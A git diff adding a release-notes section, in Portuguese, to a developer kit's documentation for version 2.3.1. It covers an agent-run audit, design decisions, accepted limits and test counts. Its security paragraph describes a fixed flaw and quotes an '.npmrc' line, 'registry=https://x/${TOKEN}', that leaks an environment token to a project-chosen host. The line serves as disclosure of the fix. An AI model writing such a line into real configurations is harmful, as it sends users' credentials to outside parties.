@@ -1802,3 +1802,52 @@ Com Node 26.15.1 no Windows. As auditorias não mudaram, e os testes delas não 
 | `npm run validate` | "Kit valid.", bloco com 8179 bytes | "Kit valid.", bloco com 8187 bytes |
 | `npm run lint:md` | 0 problemas em 291 arquivos | 0 problemas em 294 arquivos |
 | `npm run pack-check` | 340 arquivos | 343 arquivos |
+
+## 22. Auditoria da 2.3.0 com agentes reais (2.3.1, 2026-12-28)
+
+Uma auditoria rodou os comandos, as fases, as personas, as skills de conhecimento, as auditorias e os gates da 2.3.0 com
+Claude Haiku 5.5: 16 cenários do E2E. Ela achou 31 itens, todos verdadeiros e resolvidos aqui. Depois vieram 79 rodadas de revisão (36
+a 114) sobre as próprias correções. O `CHANGELOG.md` descreve cada efeito; esta seção guarda as decisões, os números e os limites. Os
+testes novos estão em `test/r16-audit.test.js` e `test-audits/test_r35_audit_fixes.py`.
+
+### Segurança
+
+O `security_scan.py` roda sem pedir permissão. **Na 2.3.0, no Windows, um `.npmrc` com `prefix=` no projeto auditado fazia o `npm audit`
+executar um programa desse projeto.** Uma linha como `registry=https://x/${TOKEN}` mandava o valor da variável de ambiente para o
+endereço escolhido pelo projeto. Agora o gerenciador roda numa cópia temporária só com dados, e um registro que só o projeto
+conhece é consultado sem as credenciais de quem audita.
+
+### Decisões
+
+| Tema | O que ficou |
+| --- | --- |
+| Dependências | A auditoria pergunta ao gerenciador do lockfile (npm, pnpm, Yarn, Bun), também em cada pasta com lockfile próprio. Sem resposta, sai `SKIPPED` com o motivo, nunca só `SECURE` |
+| Lint | Roda sem `--fix` e compara os arquivos antes e depois. Quando nada sobra para corrigir, o script verdadeiro roda também e decide. Nenhum passo some: ele roda, ou a checagem sai `SKIPPED` |
+| Testes esquecidos | `test_runner.py` nomeia a suíte e os arquivos que não rodaram. O código de saída não muda |
+| `noindex` | A página só sai da auditoria quando a tag é estática. Na dúvida, ela é auditada |
+| SQL numa linha de log | `medium`, que não reprova. SQL montado para o banco continua `critical` |
+| Código fora de uma feature | O `redevkit-verify` cobre esse código em `specs/verification.md`; antes só uma liberação manual o levava ao deploy |
+| Defeito antigo | Vira risco conhecido quando já existia antes da feature e a spec o deixou de fora; não para mais a verificação no G3 |
+| Auditoria que estoura o tempo | Roda mais uma vez sozinha e depois entra como não verificada |
+| Ferramenta `Agent` da `orchestrator` | Ficou como na 2.3.0: tirá-la quebrava `claude --agent orchestrator` |
+
+### Limites aceitos
+
+- A busca de injeção não segue `"… id = " + (id + 1)` nem funções próprias em volta do texto. Um alarme falso num código revisado se
+  resolve com `redevkit: allow-pattern (motivo)` na linha. O `kit/audits/README.md` lista os outros casos.
+- O lint sai `SKIPPED`, com o motivo, em `call`, `if exist`, `uvx` e em tarefas do `nx` sem nada afetado. Os linters de PHP (Pint,
+  PHPStan, PHPCS) não rodam.
+- Um Vitest sem arquivos antes do Playwright sai `SKIPPED` sem citar o Playwright. Arquivos ignorados pelo git não entram na
+  comparação do lint.
+
+### Checagens finais desta rodada
+
+Com Node 26.15.1 e Python 3.14 no Windows. A CI roda as mesmas suítes no Linux e no Windows, e as auditorias também no Python 3.9.
+
+| Checagem | 2.3.0 | 2.3.1 |
+| --- | --- | --- |
+| `npm test` | 922 testes, 921 aprovados, 1 pulado | 952 testes, 951 aprovados, 1 pulado |
+| `npm run test:audits` | 1434 testes OK, 2 pulados | 1523 testes OK, 2 pulados |
+| `npm run validate` | "Kit valid.", bloco com 8187 bytes | "Kit valid.", bloco com 8192 bytes, o máximo |
+| `npm run lint:md` | 0 problemas em 294 arquivos | 0 problemas em 294 arquivos |
+| `npm run pack-check` | 343 arquivos | 343 arquivos |
